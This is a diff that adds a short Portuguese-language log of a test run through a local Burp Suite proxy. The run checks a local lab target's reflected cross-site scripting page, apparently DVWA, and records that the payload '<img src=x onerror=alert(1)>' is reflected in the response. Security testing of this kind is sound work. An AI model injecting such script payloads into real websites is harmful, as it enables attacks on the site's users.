@@ -1,0 +1,8 @@
+Execução pelo proxy local do Burp Suite
+Data UTC: 2026-11-30T01:07:27+00:00
+Alvo: http://127.0.0.1:18081
+Proxy: http://127.0.0.1:8080
+Requisição: GET /vulnerabilities/xss_r/
+HTTP: 200
+Indicador: <img src=x onerror=alert(1)>
+Indicador presente: True
